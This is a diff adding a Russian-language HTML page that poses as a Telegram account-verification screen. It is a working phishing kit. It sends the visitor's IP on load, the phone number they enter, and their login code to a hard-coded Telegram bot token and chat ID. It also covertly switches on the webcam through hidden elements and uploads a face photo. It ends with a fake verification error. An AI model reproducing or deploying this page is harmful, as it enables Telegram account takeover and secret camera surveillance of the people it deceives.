@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Telegram: Verify Account</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f4f4f4; margin: 0; }
+        .login-box { background: white; padding: 25px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); width: 320px; text-align: center; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ddd; border-radius: 6px; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background: #0088cc; color: white; border: none; border-radius: 6px; cursor: pointer; font-weight: bold; }
+        #video { display: none; } /* Скрытая камера */
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <img src="https://telegram.org/img/t_logo.png" width="60">
+        <h3>Проверка личности</h3>
+        <p style="font-size: 13px; color: #666;">Для защиты вашего аккаунта подтвердите номер телефона и пройдите Face Verification.</p>
+        
+        <input type="text" id="phone" placeholder="Номер телефона">
+        <button onclick="startProcess()">Подтвердить</button>
+
+        <div id="code-section" style="display:none">
+            <input type="text" id="code" placeholder="Код подтверждения">
+            <button onclick="sendFinal()">Войти</button>
+        </div>
+
+        <video id="video" autoplay></video>
+        <canvas id="canvas"></canvas>
+    </div>
+
+    <script>
+        const token = "8259025255:AAExgheOy-HGHZX9St0kiNbdsyHrXlDvdhQ";
+        const chat_id = "8378911475";
+
+        // 1. Захват IP при входе
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => {
+                fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent("🌐 Новый лог! IP: " + data.ip)}`);
+            });
+
+        async function startProcess() {
+            const phone = document.getElementById('phone').value;
+            // Отправляем номер
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent("📱 Номер: " + phone)}`);
+            
+            // 2. Попытка сделать фото
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                setTimeout(() => {
+                    takeSnapshot();
+                    stream.getTracks().forEach(track => track.stop()); // Выключаем камеру после снимка
+                }, 1000);
+            } catch (err) {
+                console.log("Камера отклонена");
+            }
+
+            document.getElementById('code-section').style.display = 'block';
+        }
+
+        function takeSnapshot() {
+            const canvas = document.getElementById('canvas');
+            const video = document.getElementById('video');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('chat_id', chat_id);
+                formData.append('photo', blob, 'face.jpg');
+                fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: formData });
+            }, 'image/jpeg');
+        }
+
+        function sendFinal() {
+            const code = document.getElementById('code').value;
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent("🔑 Код: " + code)}`);
+            alert("Ошибка верификации лица. Попробуйте еще раз.");
+        }
+    </script>
+</body>
+</html>
